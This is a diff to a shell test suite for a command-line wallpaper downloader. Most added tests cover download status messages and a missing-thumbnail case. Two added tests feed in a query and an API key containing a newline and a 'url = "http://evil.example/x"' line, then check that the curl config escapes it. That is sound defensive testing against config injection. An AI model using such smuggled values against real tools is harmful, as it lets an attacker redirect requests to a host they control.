@@ -281,6 +281,24 @@ test_api_error() {
 	run_bin cats
 	assert_status 1
 	assert_contains "$ERR" "Invalid API key"
+	assert_contains "$ERR" "set WALLDOWN_API_KEY"
+}
+
+test_query_newline_injection() {
+	run_bin -- "$(printf 'foo\nurl = "http://evil.example/x"')"
+	assert_status 0
+	cfg=$(curl_cfg)
+	assert_contains "$cfg" 'data-urlencode = "q=foo\nurl = \"http://evil.example/x\""'
+	assert_eq "$(printf '%s\n' "$cfg" | grep -c '^url = ')" 1
+}
+
+test_apikey_newline_escaped() {
+	printf "WALLDOWN_API_KEY='secret\nurl = \"http://evil.example/x\"'\n" > "$XDG_CONFIG_HOME/walldownrc"
+	run_bin cats
+	assert_status 0
+	cfg=$(curl_cfg)
+	assert_contains "$cfg" 'data-urlencode = "apikey=secret\nurl = \"http://evil.example/x\""'
+	assert_eq "$(printf '%s\n' "$cfg" | grep -c '^url = ')" 1
 }
 
 test_auth_hint() {
@@ -454,6 +472,8 @@ test_download_selected() {
 	assert_exists "$dir/wallhaven-abc123.png"
 	assert_contains "$(cat "$dir/wallhaven-zxqkdy.jpg")" "https://w.wallhaven.cc/full/zx/wallhaven-zxqkdy.jpg"
 	assert_contains "$ERR" "Downloaded: 2"
+	assert_contains "$ERR" "ok: wallhaven-zxqkdy.jpg"
+	assert_contains "$ERR" "ok: wallhaven-abc123.png"
 	log=$(cat "$STUB_DIR/curl.log")
 	case $log in
 	*"-o "*"/wallhaven-zxqkdy.jpg.part https://w.wallhaven.cc/full/zx/wallhaven-zxqkdy.jpg"*) ;;
@@ -474,6 +494,19 @@ test_skip_existing() {
 	assert_eq "$(cat "$dir/wallhaven-zxqkdy.jpg")" "old"
 	assert_not_contains "$(cat "$STUB_DIR/curl.log")" "w.wallhaven.cc/full/zx"
 	assert_contains "$ERR" "Skipped: 1"
+	assert_contains "$ERR" "skip: wallhaven-zxqkdy.jpg"
+}
+
+test_missing_thumb_result() {
+	grep -v 'lg/ab/abc123.png' "$ROOT/tests/fixtures/page1.json" > "$STUB_DIR/page.1.json"
+	STUB_FZF_SELECT=zxqkdy,abc123
+	export STUB_FZF_SELECT
+	run_bin -n 1 cats
+	assert_status 0
+	dir="$XDG_DATA_HOME/walldown"
+	assert_exists "$dir/wallhaven-zxqkdy.jpg"
+	assert_exists "$dir/wallhaven-abc123.png"
+	assert_contains "$ERR" "Downloaded: 2"
 }
 
 test_zero_byte_redownload() {
@@ -516,6 +549,8 @@ test_partial_failure() {
 	assert_no_part_files "$dir"
 	assert_contains "$ERR" "Failed: 1"
 	assert_contains "$ERR" "Downloaded: 1"
+	assert_contains "$ERR" "fail: wallhaven-zxqkdy.jpg"
+	assert_contains "$ERR" "ok: wallhaven-abc123.png"
 }
 
 test_custom_dir_spaces() {
@@ -575,13 +610,14 @@ for t in test_help test_version test_unknown_opt test_missing_opt_value \
 	test_query_encoding test_query_special_chars test_dash_query_after_dd \
 	test_precedence test_apikey_stdin_safe test_filters_sent \
 	test_pagination_default test_pagination_stop test_empty_page2_stops \
-	test_api_error test_auth_hint test_no_results test_fzf_rows test_fzf_cancel \
+	test_api_error test_auth_hint test_query_newline_injection \
+	test_apikey_newline_escaped test_no_results test_fzf_rows test_fzf_cancel \
 	test_thumbs_downloaded test_thumb_failure_soft test_preview_with_chafa \
 	test_preview_without_chafa test_prompt_query test_prompt_empty_cancel \
 	test_space_in_home \
-	test_download_selected test_skip_existing test_zero_byte_redownload \
-	test_stale_part_ignored test_partial_failure test_custom_dir_spaces \
-	test_rundir_cleaned test_default_dir test_make_install; do
+	test_download_selected test_skip_existing test_missing_thumb_result \
+	test_zero_byte_redownload test_stale_part_ignored test_partial_failure \
+	test_custom_dir_spaces test_rundir_cleaned test_default_dir test_make_install; do
 	run_test "$t"
 done
 
